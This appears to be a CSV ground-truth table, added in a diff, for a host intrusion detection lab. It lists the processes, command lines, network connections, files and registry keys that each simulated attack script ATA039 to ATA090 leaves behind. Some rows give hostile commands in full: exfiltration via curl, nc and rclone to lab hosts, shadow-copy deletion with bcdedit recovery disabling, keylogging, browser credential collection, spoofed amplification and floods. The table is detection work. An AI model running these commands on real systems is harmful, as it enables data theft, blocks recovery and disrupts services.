+ATA039_ataque.sh,linea_de_comandos,rsync -a --stats,no,"rsync -a --stats ""$URL"" ""$DEST/"""
+ATA039_ataque.sh,linea_de_comandos,rsync://192.168.65.128:9873/share/,no,URL del recurso rsync remoto
+ATA039_ataque.sh,red,192.168.65.128:9873 tcp,no,rsync se conecta al demonio rsync del manager
+ATA039_ataque.sh,fichero,/home/angel/lab-attack/ATA039/share_copy/*,si,rsync deposita aqui los ficheros copiados del recurso
+ATA040_ataque.sh,proceso,rsync,no,rsync envia el staging al recurso remoto
+ATA040_ataque.sh,linea_de_comandos,rsync://192.168.65.128:9873/incoming/ATA040/,no,destino rsync remoto de staging
+ATA040_ataque.sh,linea_de_comandos,rsync -a --stats,no,"rsync -a --stats ""$STAGE/"" ""$URL"""
+ATA040_ataque.sh,red,192.168.65.128:9873 tcp,no,rsync se conecta al demonio rsync del manager
+ATA040_ataque.sh,fichero,/home/angel/lab-attack/ATA040/staging/*,si,ficheros CSV creados en staging y leidos por rsync
+ATA041_ataque.sh,proceso,openssl,no,openssl genera par RSA y cifra el extracto con pkeyutl
+ATA041_ataque.sh,proceso,curl,no,curl envia el blob cifrado por POST
+ATA041_ataque.sh,linea_de_comandos,genpkey -algorithm RSA,no,openssl genpkey -algorithm RSA -pkeyopt rsa_keygen_bits:2048
+ATA041_ataque.sh,linea_de_comandos,pkeyutl -encrypt -pubin -inkey,no,openssl pkeyutl -encrypt cifra con la clave publica
+ATA041_ataque.sh,linea_de_comandos,192.168.65.1:9090/exfil/ATA041,no,URL de exfiltracion en la orden curl
+ATA041_ataque.sh,red,192.168.65.1:9090 tcp,no,curl POST al receptor
+ATA041_ataque.sh,fichero,/home/angel/lab-attack/ATA041/extracto_clientes_2026.txt.enc,si,openssl pkeyutl -out crea el blob cifrado
+ATA041_ataque.sh,fichero,/home/angel/lab-attack/ATA041/efimera_priv.pem,si,openssl genpkey crea la clave privada efimera
+ATA042_ataque.sh,proceso,nc.openbsd,no,nc.openbsd envia el fichero en claro por TCP
+ATA042_ataque.sh,linea_de_comandos,-N -w 5 192.168.65.1 9091,no,"nc.openbsd -N -w 5 ""$HOST"" ""$TCP_PORT"" < ""$PLAIN"""
+ATA042_ataque.sh,red,192.168.65.1:9091 tcp,no,conexion TCP cruda con el contenido en claro
+ATA042_ataque.sh,fichero,/home/angel/lab-attack/ATA042/extracto_clientes_2026.txt,si,fichero creado y leido por nc.openbsd para enviarlo
+ATA043_ataque.sh,proceso,wget,no,wget POST de JSON a un webhook
+ATA043_ataque.sh,linea_de_comandos,--post-file=/home/angel/lab-attack/ATA043/webhook_payload.json,no,"wget --post-file=""$PAYLOAD"""
+ATA043_ataque.sh,linea_de_comandos,192.168.65.1:9090/hook,no,URL del webhook en la orden wget
+ATA043_ataque.sh,red,192.168.65.1:9090 tcp,no,wget POST a /hook
+ATA043_ataque.sh,fichero,/home/angel/lab-attack/ATA043/webhook_payload.json,si,payload JSON creado y leido por wget
+ATA044_ataque.sh,proceso,losetup,no,losetup --find --show --read-only asocia la imagen del medio extraible
+ATA044_ataque.sh,proceso,mount,no,mount -o ro monta el medio extraible
+ATA044_ataque.sh,proceso,cp,no,cp -p copia los documentos del medio a collected
+ATA044_ataque.sh,linea_de_comandos,losetup --find --show --read-only,no,"sudo_cmd losetup --find --show --read-only ""$IMG"""
+ATA044_ataque.sh,linea_de_comandos,mount -o ro,no,"sudo_cmd mount -o ro ""$LOOP"" ""$MNT"""
+ATA044_ataque.sh,fichero,/home/angel/lab-attack/ATA044/removable.img,si,imagen del medio extraible leida via loop
+ATA044_ataque.sh,fichero,/home/angel/lab-attack/ATA044/collected/*,si,"cp -p deja aqui los documentos recopilados (csv, txt, pdf)"
+ATA045_ataque.sh,proceso,dd,no,dd rellena /dev/shm con 512 MiB de ceros
+ATA045_ataque.sh,proceso,timeout,no,timeout acota el dd a MAX_TIME segundos
+ATA045_ataque.sh,linea_de_comandos,of=/dev/shm/ATA045_fill,no,"dd if=/dev/zero of=""$FILL"" bs=1M count=512"
+ATA045_ataque.sh,linea_de_comandos,bs=1M count=512,no,dd escribe 512 MiB en memoria compartida
+ATA045_ataque.sh,fichero,/dev/shm/ATA045_fill,no,fichero de 512 MiB creado en tmpfs y luego borrado
+ATA046_ataque.sh,proceso,curl,no,curl lanza 16 peticiones caras al endpoint /compute
+ATA046_ataque.sh,proceso,xargs,no,xargs -P 4 lanza curl en paralelo
+ATA046_ataque.sh,linea_de_comandos,127.0.0.1:9093/compute,no,URL del endpoint de calculo caro
+ATA046_ataque.sh,linea_de_comandos,--silent --output /dev/null --max-time 15,no,opciones del curl de la rafaga
+ATA046_ataque.sh,red,127.0.0.1:9093 tcp,no,16 conexiones HTTP a la app local
+ATA046_ataque.sh,fichero,/home/angel/lab-attack/ATA046/times.txt,si,curl --write-out se redirige a times.txt
+ATA046_ataque.sh,fichero,/home/angel/lab-attack/ATA046/app.log,si,la app escribe una linea por peticion recibida
+ATA047_ataque.sh,proceso,curl,no,curl lanza 400 peticiones al servicio local
+ATA047_ataque.sh,proceso,xargs,no,xargs -P 20 lanza curl en paralelo
+ATA047_ataque.sh,linea_de_comandos,127.0.0.1:9094/ping,no,URL del servicio inundado
+ATA047_ataque.sh,red,127.0.0.1:9094 tcp,no,400 conexiones HTTP al servicio local
+ATA047_ataque.sh,fichero,/home/angel/lab-attack/ATA047/service.log,si,el servicio escribe una linea por peticion
+ATA048_ataque.sh,proceso,nc.openbsd,no,8 procesos nc envian 8 MiB cada uno por TCP (el guion comprueba pgrep -x nc.openbsd)
+ATA048_ataque.sh,linea_de_comandos,nc -N 192.168.65.1 9091,no,head -c ... /dev/zero | nc -N $HOST $PORT
+ATA048_ataque.sh,linea_de_comandos,-c 8388608 /dev/zero,no,head -c 8 MiB de ceros hacia nc
+ATA048_ataque.sh,red,192.168.65.1:9091 tcp,no,8 conexiones TCP simultaneas con volumen
+ATA049_ataque.sh,proceso,rclone,no,rclone copy sube el directorio exfil a un almacenamiento WebDAV
+ATA049_ataque.sh,linea_de_comandos,--config /home/angel/lab-attack/ATA049/rclone.conf copy,no,"./rclone --config ""$CONF"" copy ""$BASE/exfil"" ""cloud:bucket/"""
+ATA049_ataque.sh,linea_de_comandos,cloud:bucket/,no,destino remoto de rclone copy
+ATA049_ataque.sh,red,192.168.65.1:9090 tcp,no,rclone se conecta por HTTP (WebDAV) al receptor
+ATA049_ataque.sh,fichero,/home/angel/lab-attack/ATA049/rclone.conf,si,"cat > ""$CONF"" crea la configuracion del remoto webdav"
+ATA049_ataque.sh,fichero,/home/angel/lab-attack/ATA049/exfil/*,si,rclone lee los ficheros de exfil para subirlos
+ATA050_ataque.sh,proceso,curl,no,curl POST de un texto con credenciales a un sitio de pegado
+ATA050_ataque.sh,linea_de_comandos,--data-binary @/home/angel/lab-attack/ATA050/filtracion/notas_internas.txt,no,"curl -X POST --data-binary @""$SRC"""
+ATA050_ataque.sh,linea_de_comandos,192.168.65.1:9090/paste,no,URL tipo paste en la orden curl
+ATA050_ataque.sh,red,192.168.65.1:9090 tcp,no,curl POST a /paste
+ATA050_ataque.sh,fichero,/home/angel/lab-attack/ATA050/filtracion/notas_internas.txt,si,texto leido por curl --data-binary
+ATA050_ataque.sh,fichero,/home/angel/lab-attack/ATA050/respuesta_paste.txt,si,curl -o guarda la respuesta del servidor
+ATA051_ataque.sh,proceso,xwd,no,xwd -root captura la pantalla completa
+ATA051_ataque.sh,linea_de_comandos,-root -out /home/angel/lab-attack/ATA051/captura_pantalla.xwd,no,"xwd -root -out ""$OUT"""
+ATA051_ataque.sh,fichero,/home/angel/lab-attack/ATA051/captura_pantalla.xwd,si,xwd escribe la captura de pantalla
+ATA051_ataque.sh,fichero,/tmp/.X11-unix/X99,no,xwd se conecta al servidor X (DISPLAY=:99) por socket unix
+ATA052_ataque.sh,proceso,xclip,no,xclip pone y lee el contenido del portapapeles
+ATA052_ataque.sh,linea_de_comandos,xclip -selection clipboard -o,no,xclip lee el portapapeles hacia portapapeles_capturado.txt
+ATA052_ataque.sh,linea_de_comandos,-selection clipboard,no,"xclip -selection clipboard < ""$HIST"" carga el historial en el portapapeles"
+ATA052_ataque.sh,fichero,/home/angel/lab-attack/ATA052/historial_simulado.txt,si,fichero leido por xclip para sembrar el portapapeles
+ATA052_ataque.sh,fichero,/home/angel/lab-attack/ATA052/portapapeles_capturado.txt,si,xclip -o redirige el portapapeles capturado a este fichero
+ATA052_ataque.sh,fichero,/tmp/.X11-unix/X99,no,xclip se conecta al servidor X (DISPLAY=:99) por socket unix
+ATA053_ataque.sh,proceso,xinput,no,xinput test-xi2 --root captura los eventos de teclado X11 (keylogger)
+ATA053_ataque.sh,proceso,xdotool,no,xdotool inyecta las pulsaciones que se capturan
+ATA053_ataque.sh,linea_de_comandos,xinput test-xi2 --root,no,"xinput test-xi2 --root > ""$KEYLOG"""
+ATA053_ataque.sh,linea_de_comandos,xdotool type --delay 60,no,xdotool type escribe usuario y password sinteticos
+ATA053_ataque.sh,fichero,/home/angel/lab-attack/ATA053/keylog.txt,si,xinput redirige aqui los eventos KeyPress capturados
+ATA053_ataque.sh,fichero,/tmp/.X11-unix/X99,no,xinput y xdotool se conectan al servidor X (DISPLAY=:99) por socket unix
+ATA054_ataque.sh,proceso,ip,no,ip netns/link/addr crea un segmento virtual aislado con veth
+ATA054_ataque.sh,proceso,perl,no,"perl ejecuta el spoofer raw, el reflector y el objetivo"
+ATA054_ataque.sh,linea_de_comandos,ip netns add tfgref,no,"ip netns add ""$NS"""
+ATA054_ataque.sh,linea_de_comandos,link add vrefa0 type veth peer name vrefb0,no,"ip link add ""$VETH_A"" type veth peer name ""$VETH_B"""
+ATA054_ataque.sh,linea_de_comandos,ATA054_spoofer.pl 192.168.65.129 5399 10.200.0.2 10053,no,perl spoofer envia paquetes UDP con IP origen falsificada
+ATA054_ataque.sh,red,10.200.0.2:10053 udp,no,el spoofer envia 25 paquetes UDP al reflector con origen falso
+ATA054_ataque.sh,red,192.168.65.129:5399 udp,no,"el reflector responde (4096 B) a la IP suplantada, amplificando"
+ATA054_ataque.sh,fichero,/home/angel/lab-attack/ATA054/spoofer.out,si,el spoofer redirige su salida aqui
+ATA055_ataque.sh,proceso,busybox,no,busybox udhcpd levanta el servidor DHCP senuelo y udhcpc pide lease
+ATA055_ataque.sh,proceso,ip,no,ip link add crea el par veth del segmento senuelo
+ATA055_ataque.sh,linea_de_comandos,busybox udhcpd -f /home/angel/lab-attack/ATA055/udhcpd.conf,no,servidor DHCP falso en el laboratorio
+ATA055_ataque.sh,linea_de_comandos,udhcpc -i vdhcp1 -f -n -q,no,cliente DHCP efimero pide lease al senuelo
+ATA055_ataque.sh,linea_de_comandos,link add vdhcp0 type veth peer name vdhcp1,no,"ip link add ""$VA"" type veth peer name ""$VB"""
+ATA055_ataque.sh,red,10.99.0.1:67 udp,no,trafico DHCP entre cliente y servidor senuelo (puertos 67/68)
+ATA055_ataque.sh,fichero,/home/angel/lab-attack/ATA055/lease.obtained,si,lease_script.sh anota el lease entregado por el senuelo
+ATA055_ataque.sh,fichero,/home/angel/lab-attack/ATA055/udhcpd.conf,si,configuracion del servidor DHCP falso leida por udhcpd
+ATA056_ataque.ps1,texto_de_guion,Invoke-WebRequest -Uri,no,Invoke-WebRequest -Uri $url -Method Put -InFile sube el fichero por HTTP PUT
+ATA056_ataque.ps1,texto_de_guion,http://192.168.65.1:9090/upload/ATA056,no,URL de destino de la exfiltracion
+ATA056_ataque.ps1,red,192.168.65.1:9090 tcp,no,Invoke-WebRequest conecta por HTTP al receptor
+ATA056_ataque.ps1,fichero,C:\lab-attack\ATA056\T1020_exfilFile.txt,si,New-Item crea el fichero que Invoke-WebRequest -InFile envia
+ATA056_ataque.ps1,texto_de_guion,This is ART IcedID Botnet Exfil Test,no,contenido del fichero exfiltrado en New-Item -Value
+ATA057_ataque.ps1,texto_de_guion,Invoke-RestMethod -Uri,no,Invoke-RestMethod -Uri $webhook_url -Method Post envia el JSON al webhook
+ATA057_ataque.ps1,texto_de_guion,http://192.168.65.1:9090/hook/ATA057,no,URL del webhook
+ATA057_ataque.ps1,red,192.168.65.1:9090 tcp,no,POST HTTP al webhook del receptor
+ATA057_ataque.ps1,fichero,C:\lab-attack\ATA057\T1567.004_loot.txt,si,Out-File crea el fichero con secretos que se envia
+ATA057_ataque.ps1,texto_de_guion,"secrets, api keys, passwords - T1567.004 atomic test",no,contenido sensible simulado que se envia al webhook
+ATA058_ataque.ps1,proceso,rclone.exe,no,& $rclone copy sube la carpeta loot a un remoto webdav
+ATA058_ataque.ps1,linea_de_comandos,copy --max-size 1700k,no,orden rclone copy con tope de tamano
+ATA058_ataque.ps1,linea_de_comandos,nube:ATA058/run_,no,destino remoto de rclone
+ATA058_ataque.ps1,red,192.168.65.1:9092 tcp,no,rclone se conecta al WebDAV definido en rclone.conf
+ATA058_ataque.ps1,fichero,C:\lab-attack\ATA058\rclone.conf,si,Set-Content crea la configuracion del remoto webdav
+ATA058_ataque.ps1,fichero,C:\lab-attack\ATA058\loot\*,si,rclone lee los ficheros de loot para subirlos
+ATA058_ataque.ps1,texto_de_guion,type = webdav,no,here-string con la configuracion del remoto de exfiltracion
+ATA059_ataque.ps1,texto_de_guion,Invoke-RestMethod -Uri,no,Invoke-RestMethod -Uri $url -Method Post envia el texto a un sitio de pegado
+ATA059_ataque.ps1,texto_de_guion,http://192.168.65.1:9090/paste/ATA059,no,URL tipo paste
+ATA059_ataque.ps1,red,192.168.65.1:9090 tcp,no,POST HTTP a /paste/ATA059
+ATA059_ataque.ps1,texto_de_guion,"secrets, api keys, passwords - T1567.003 atomic test",no,contenido sensible simulado que se publica
+ATA060_ataque.ps1,texto_de_guion,"[runspacefactory]::CreateRunspacePool(1, 4)",no,crea un pool de 4 runspaces para saturar la CPU
+ATA060_ataque.ps1,texto_de_guion,[powershell]::Create(),no,cada trabajador ejecuta un bucle de CPU con AddScript/BeginInvoke
+ATA060_ataque.ps1,texto_de_guion,RunspacePool = $pool,no,asigna los trabajadores al pool de 4 hilos
+ATA061_ataque.ps1,texto_de_guion,[System.Security.Cryptography.Aes]::Create(),no,cifrado AES con .NET dentro de PowerShell
+ATA061_ataque.ps1,texto_de_guion,CreateEncryptor().TransformFinalBlock,no,cifra el contenido de cada fichero
+ATA061_ataque.ps1,fichero,C:\lab-attack\ATA061\datos\*.enc,si,WriteAllBytes crea una copia cifrada por cada fichero
+ATA061_ataque.ps1,fichero,C:\lab-attack\ATA061\datos\*.dec,si,WriteAllBytes crea la copia descifrada de comprobacion
+ATA061_ataque.ps1,fichero,C:\lab-attack\ATA061\datos\*.txt,si,los ficheros de datos son leidos con ReadAllBytes
+ATA062_ataque.ps1,fichero,C:\lab-attack\ATA062\datos\toy_*.txt,si,"5 ficheros se crean, se sobrescriben con ceros y se borran"
+ATA062_ataque.ps1,texto_de_guion,[System.IO.File]::WriteAllBytes(,no,sobrescribe cada fichero con ceros antes de borrarlo
+ATA062_ataque.ps1,texto_de_guion,TFG toy file,no,contenido de los ficheros de juguete creados con Set-Content
+ATA063_ataque.ps1,proceso,vssadmin.exe,no,vssadmin delete shadows /all /quiet borra las copias de sombra
+ATA063_ataque.ps1,proceso,bcdedit.exe,no,bcdedit /set desactiva la recuperacion de arranque
+ATA063_ataque.ps1,proceso,reagentc.exe,no,reagentc /disable desactiva el entorno de recuperacion de Windows
+ATA063_ataque.ps1,linea_de_comandos,delete shadows /all /quiet,no,& $vss delete shadows /all /quiet
+ATA063_ataque.ps1,linea_de_comandos,recoveryenabled no,no,"& $bcd /set ""{default}"" recoveryenabled no"
+ATA063_ataque.ps1,linea_de_comandos,bootstatuspolicy ignoreallfailures,no,"& $bcd /set ""{default}"" bootstatuspolicy ignoreallfailures"
+ATA063_ataque.ps1,linea_de_comandos,reagentc.exe /disable,no,& $reg /disable
+ATA063_ataque.ps1,registro,HKLM\BCD00000000,no,bcdedit /set modifica el almacen BCD (colmena BCD00000000)
+ATA064_ataque.ps1,servicio_o_tarea,TFG-Svc-1489,no,"New-Service crea, Start/Stop-Service lo arrancan y paran y Remove-CimInstance lo borra"
+ATA064_ataque.ps1,registro,HKLM\SYSTEM\CurrentControlSet\Services\TFG-Svc-1489,no,New-Service y Remove-CimInstance crean y borran la clave del servicio
+ATA064_ataque.ps1,fichero,C:\lab-attack\ATA064\ToyService.exe,si,Add-Type -OutputAssembly compila el binario del servicio
+ATA064_ataque.ps1,proceso,toyservice.exe,no,Start-Service arranca el binario del servicio
+ATA064_ataque.ps1,proceso,csc.exe,no,Add-Type -OutputAssembly invoca el compilador de C#
+ATA064_ataque.ps1,texto_de_guion,New-Service -Name,no,New-Service -Name $svc crea el servicio
+ATA064_ataque.ps1,texto_de_guion,Stop-Service,no,Stop-Service $svc -Force detiene el servicio (T1489)
+ATA064_ataque.ps1,texto_de_guion,Remove-CimInstance,no,borra el servicio mediante Win32_Service
+ATA065_ataque.ps1,servicio_o_tarea,tfg_toy_1531,no,New-LocalUser crea la cuenta y Remove-LocalUser la elimina
+ATA065_ataque.ps1,registro,HKLM\SAM\SAM\Domains\Account\Users\Names\tfg_toy_1531,no,crear y borrar un usuario local crea y elimina su entrada en SAM
+ATA065_ataque.ps1,texto_de_guion,New-LocalUser -Name,no,New-LocalUser -Name $user -NoPassword crea la cuenta
+ATA065_ataque.ps1,texto_de_guion,Remove-LocalUser -Name,no,Remove-LocalUser -Name $user elimina la cuenta (T1531)
+ATA066_ataque.ps1,fichero,C:\lab-attack\ATA066\web\index.html,si,Set-Content sobrescribe el index con la pagina de defacement
+ATA066_ataque.ps1,texto_de_guion,<html><body><h1>TFG-DEFACED</h1>,no,contenido de defacement escrito con Set-Content
+ATA066_ataque.ps1,texto_de_guion,HIDS lab - T1491.001,no,texto de la pagina defaced
+ATA067_ataque.ps1,proceso,shutdown.exe,no,& $shutdown /r /t 5 /f reinicia el equipo
+ATA067_ataque.ps1,linea_de_comandos,/r /t 5 /f,no,argumentos de shutdown.exe: reinicio en 5 s forzado
+ATA067_ataque.ps1,texto_de_guion,comando=shutdown /r /t 5 /f,no,el guion declara el comando de reinicio ejecutado
+ATA068_ataque.ps1,texto_de_guion,-Recurse -File | Sort-Object FullName,no,enumeracion recursiva de ficheros de datos locales (T1005)
+ATA068_ataque.ps1,fichero,C:\lab-attack\ATA068\datos\doc_*.txt,si,20 ficheros creados y enumerados/leidos por Get-ChildItem
+ATA068_ataque.ps1,fichero,C:\lab-attack\ATA068\evidencias\inventario.txt,si,Out-File escribe el inventario recolectado
+ATA069_ataque.ps1,texto_de_guion,Compress-Archive -Path,no,Compress-Archive -Path ... -DestinationPath $zip archiva los datos
+ATA069_ataque.ps1,texto_de_guion,System.IO.Compression.FileSystem,no,Add-Type del ensamblado de compresion para abrir el zip
+ATA069_ataque.ps1,fichero,C:\lab-attack\ATA069\evidencias\datos.zip,si,Compress-Archive crea el archivo zip
+ATA069_ataque.ps1,fichero,C:\lab-attack\ATA069\datos\doc_*.txt,si,20 ficheros creados y leidos por Compress-Archive
+ATA070_ataque.ps1,proceso,robocopy.exe,no,robocopy copia los datos al directorio de staging
+ATA070_ataque.ps1,linea_de_comandos,/E /NFL /NDL /NJH /NJS /NP,no,orden robocopy datos staging con estas opciones
+ATA070_ataque.ps1,fichero,C:\lab-attack\ATA070\staging\*,si,robocopy deja aqui los 30 ficheros reunidos
+ATA070_ataque.ps1,fichero,C:\lab-attack\ATA070\datos\item_*.txt,si,ficheros de origen creados y leidos por robocopy
+ATA071_ataque.ps1,texto_de_guion,[Windows.Forms.SystemInformation]::VirtualScreen,no,obtiene la geometria de toda la pantalla para capturarla
+ATA071_ataque.ps1,texto_de_guion,CopyFromScreen,no,Graphics.CopyFromScreen captura los pixeles de la pantalla
+ATA071_ataque.ps1,fichero,C:\lab-attack\ATA071\evidencias\screen.png,si,Bitmap.Save escribe la captura de pantalla
+ATA072_ataque.ps1,texto_de_guion,Set-Clipboard -Value,no,Set-Clipboard -Value $seed escribe en el portapapeles
+ATA072_ataque.ps1,texto_de_guion,Get-Clipboard -Raw,no,Get-Clipboard -Raw lee el portapapeles (T1115)
+ATA072_ataque.ps1,texto_de_guion,TFG-CLIP-2026-B1.3,no,valor sembrado y leido del portapapeles
+ATA072_ataque.ps1,fichero,C:\lab-attack\ATA072\evidencias\clipboard.txt,si,Out-File guarda el contenido capturado del portapapeles
+ATA073_ataque.ps1,texto_de_guion,GetAsyncKeyState(int vKey),no,P/Invoke de user32 para sondear el teclado (keylogger)
+ATA073_ataque.ps1,texto_de_guion,public static extern void keybd_event,no,P/Invoke que inyecta pulsaciones sinteticas
+ATA073_ataque.ps1,texto_de_guion,"DllImport(""user32.dll"")",no,importacion de user32.dll para captura de entrada
+ATA073_ataque.ps1,fichero,C:\lab-attack\ATA073\evidencias\key.log,si,Out-File escribe la secuencia de teclas capturadas
+ATA074_ataque.ps1,proceso,curl.exe,no,& $curl -s -S -X POST envia el payload por HTTP
+ATA074_ataque.ps1,linea_de_comandos,-s -S -X POST --data-binary,no,curl.exe POST con el cuerpo de un fichero
+ATA074_ataque.ps1,linea_de_comandos,192.168.65.1:9090/upload/ATA074,no,URL destino de la exfiltracion sobre el canal
+ATA074_ataque.ps1,red,192.168.65.1:9090 tcp,no,curl.exe conecta al receptor por HTTP
+ATA074_ataque.ps1,fichero,C:\lab-attack\ATA074\payload.txt,si,Set-Content crea el payload concatenado que curl envia
+ATA074_ataque.ps1,fichero,C:\lab-attack\ATA074\datos\exfil_*.txt,si,20 ficheros creados y leidos para componer el payload
+ATA075_ataque.ps1,red,192.168.65.1:9091 tcp,no,"TcpClient.Connect($sink, $port) envia el blob cifrado por TCP crudo"
+ATA075_ataque.ps1,texto_de_guion,System.Net.Sockets.TcpClient,no,New-Object TcpClient abre la conexion de exfiltracion
+ATA075_ataque.ps1,texto_de_guion,[Security.Cryptography.Aes]::Create(),no,cifrado AES-256 de los datos antes de enviarlos
+ATA075_ataque.ps1,fichero,C:\lab-attack\ATA075\payload.txt,si,Set-Content crea el payload en claro que se cifra
+ATA075_ataque.ps1,fichero,C:\lab-attack\ATA075\datos\doc_*.txt,si,20 ficheros creados y leidos para componer el payload
+ATA076_ataque.ps1,red,192.168.65.1:9090 tcp,no,Invoke-WebRequest POST del blob RSA al receptor
+ATA076_ataque.ps1,texto_de_guion,[Security.Cryptography.RSA]::Create(2048),no,cifrado asimetrico RSA-2048 con .NET
+ATA076_ataque.ps1,texto_de_guion,RSAEncryptionPadding]::OaepSHA256,no,$rsa.Encrypt(...OaepSHA256) cifra el contenido
+ATA076_ataque.ps1,texto_de_guion,Invoke-WebRequest -Uri,no,Invoke-WebRequest -Uri $url -Method POST envia el cifrado
+ATA076_ataque.ps1,texto_de_guion,/upload/ATA076,no,ruta de exfiltracion en la URL
+ATA077_ataque.ps1,red,192.168.65.1:9091 tcp,no,"TcpClient.Connect($sink, $port) envia el payload en claro por TCP crudo"
+ATA077_ataque.ps1,texto_de_guion,System.Net.Sockets.TcpClient,no,New-Object TcpClient abre la conexion de exfiltracion
+ATA077_ataque.ps1,fichero,C:\lab-attack\ATA077\payload.txt,si,Set-Content crea el payload en claro que se envia
+ATA078_ataque.ps1,proceso,git.exe,no,git init/add/commit/push mueve los ficheros a un repositorio
+ATA078_ataque.ps1,linea_de_comandos,init --bare,no,& $git init --bare $repo crea el repositorio destino
+ATA078_ataque.ps1,linea_de_comandos,push -u origin main,no,& $git push -u origin main envia el commit
+ATA078_ataque.ps1,fichero,C:\lab-attack\ATA078\repo.git\*,si,el repositorio bare recibe objetos y refs del push
+ATA078_ataque.ps1,fichero,C:\lab-attack\ATA078\work\datos\exfil_*.txt,si,20 ficheros creados en el arbol de trabajo y anadidos a git
+ATA079_ataque.ps1,proceso,schtasks.exe,no,schtasks /create /query /delete gestiona una tarea programada
+ATA079_ataque.ps1,proceso,curl.exe,no,la tarea ejecuta post.cmd que lanza curl.exe POST
+ATA079_ataque.ps1,linea_de_comandos,/create /tn TFG-ATA079,no,& schtasks.exe /create /tn $task /tr ... /sc once
+ATA079_ataque.ps1,servicio_o_tarea,TFG-ATA079,no,tarea programada creada y borrada por el guion
+ATA079_ataque.ps1,registro,HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Schedule\TaskCache\Tree\TFG-ATA079,no,schtasks /create registra la tarea en TaskCache
+ATA079_ataque.ps1,fichero,C:\lab-attack\ATA079\post.cmd,si,Set-Content crea el script que la tarea ejecuta
+ATA079_ataque.ps1,fichero,C:\lab-attack\ATA079\payload.txt,si,payload creado y enviado por curl desde la tarea
+ATA079_ataque.ps1,red,192.168.65.1:9090 tcp,no,curl POST a /upload/ATA079 lanzado por la tarea
+ATA080_ataque.ps1,proceso,sqlite3.exe,no,"sqlite3 crea la BD, la vuelca con .dump y la consulta"
+ATA080_ataque.ps1,linea_de_comandos,datos.db .dump,no,"& $sqlite $db "".dump"" vuelca toda la base de datos"
+ATA080_ataque.ps1,fichero,C:\lab-attack\ATA080\datos.db,si,sqlite3 crea la base SQLite y la lee
+ATA080_ataque.ps1,fichero,C:\lab-attack\ATA080\dump.sql,si,Set-Content guarda el volcado de la BD
+ATA080_ataque.ps1,fichero,C:\lab-attack\ATA080\crear.sql,si,Set-Content crea el SQL que sqlite3 .read ejecuta
+ATA081_ataque.ps1,fichero,C:\lab-attack\ATA081\perfil\outlook.pst,si,WriteAllBytes crea el PST y Copy-Item lo recolecta
+ATA081_ataque.ps1,fichero,C:\lab-attack\ATA081\perfil\msg_*.eml,si,20 mensajes creados y copiados
+ATA081_ataque.ps1,fichero,C:\lab-attack\ATA081\evidencias\mail\*,si,Copy-Item deja aqui las copias del correo recolectado
+ATA081_ataque.ps1,texto_de_guion,| Copy-Item -Destination,no,$files | Copy-Item -Destination $mail copia el correo del perfil
+ATA081_ataque.ps1,texto_de_guion,TFG-PST-SINTETICO-,no,contenido del PST sintetico recolectado
+ATA082_ataque.ps1,fichero,C:\lab-attack\ATA082\perfil\Default\Cookies,si,base SQLite de cookies del navegador creada y copiada
+ATA082_ataque.ps1,fichero,C:\lab-attack\ATA082\perfil\Default\Login Data,si,base SQLite de credenciales del navegador creada y copiada
+ATA082_ataque.ps1,fichero,C:\lab-attack\ATA082\evidencias\browser\*,si,Copy-Item deja aqui Cookies y Login Data
+ATA082_ataque.ps1,texto_de_guion,SQLite format 3,no,cabecera de fichero SQLite escrita en los ficheros de navegador de juguete
+ATA082_ataque.ps1,texto_de_guion,function New-SqliteToy,no,funcion que fabrica las bases de cookies y login
+ATA083_ataque.ps1,fichero,C:\lab-attack\ATA083\mailbox\bomb_*.eml,si,se crean 25 mensajes bomb_NN.eml en el buzon
+ATA083_ataque.ps1,texto_de_guion,bomb_{0:D2}.eml,no,nombre de los mensajes del bombardeo de correo
+ATA083_ataque.ps1,texto_de_guion,From: bomb@tfg.local,no,cabecera de los mensajes del bombardeo
+ATA084_ataque.ps1,fichero,C:\lab-attack\ATA084\libro.csv,si,libro contable creado y leido por Import-Csv
+ATA084_ataque.ps1,fichero,C:\lab-attack\ATA084\libro_after.csv,si,Export-Csv escribe el libro con saldos manipulados
+ATA084_ataque.ps1,texto_de_guion,Export-Csv -Path,no,$rows | Export-Csv -Path $after escribe los datos alterados
+ATA085_ataque.ps1,red,192.168.65.1:9091 tcp,no,8 conexiones TcpClient de 8 MiB cada una (flood volumetrico)
+ATA085_ataque.ps1,texto_de_guion,System.Net.Sockets.TcpClient,no,New-Object TcpClient abre cada conexion del flood
+ATA085_ataque.ps1,texto_de_guion,New-Object byte[] 65536,no,bufer de 64 KiB que se envia repetidamente
+ATA086_ataque.ps1,texto_de_guion,New-Object byte[] (64 * 1024 * 1024),no,reserva 8 bloques de 64 MiB y los toca para agotar memoria
+ATA086_ataque.ps1,texto_de_guion,[GC]::Collect(),no,libera la memoria reservada tras la espera
+ATA087_ataque.ps1,red,127.0.0.1:9094 tcp,no,200 intentos de conexion al servicio local de un solo cliente
+ATA087_ataque.ps1,texto_de_guion,System.Net.Sockets.TcpListener,no,Start-Job levanta un listener TCP que sirve la conexion durante 5 s
+ATA087_ataque.ps1,texto_de_guion,AcceptTcpClient(),no,el servicio acepta y retiene cada conexion
+ATA087_ataque.ps1,texto_de_guion,Start-Job -ScriptBlock,no,el servicio y la inundacion corren en trabajos de PowerShell
+ATA088_ataque.ps1,red,192.168.65.1:9091 tcp,no,una conexion TCP que envia 32 MiB al receptor
+ATA088_ataque.ps1,texto_de_guion,System.Net.Sockets.TcpClient,no,New-Object TcpClient abre la conexion del flood
+ATA088_ataque.ps1,texto_de_guion,New-Object byte[] 65536,no,bufer de 64 KiB que se envia repetidamente
+ATA089_ataque.ps1,red,127.0.0.1:9093 tcp,no,10 trabajadores lanzan 20 peticiones lentas cada uno a la app local
+ATA089_ataque.ps1,texto_de_guion,System.Net.HttpListener,no,la app local es un HttpListener en un trabajo
+ATA089_ataque.ps1,texto_de_guion,GetContextAsync(),no,la app atiende peticiones una a una
+ATA089_ataque.ps1,texto_de_guion,"Invoke-WebRequest ""$u/slow""",no,cada trabajador inunda el endpoint /slow
+ATA089_ataque.ps1,texto_de_guion,-UseBasicParsing -TimeoutSec 5,no,parametros de las peticiones de inundacion
+ATA090_ataque.ps1,red,127.0.0.1:5353 udp,no,100 consultas UDP al amplificador local
+ATA090_ataque.ps1,red,127.0.0.2:5354 udp,no,el amplificador responde con 4096 B a la victima suplantada
+ATA090_ataque.ps1,texto_de_guion,System.Net.Sockets.UdpClient,no,UdpClient para amplificador y cliente victima
+ATA090_ataque.ps1,texto_de_guion,[System.Net.Sockets.SocketOptionLevel]::Socket,no,opcion ReuseAddress para compartir puerto UDP
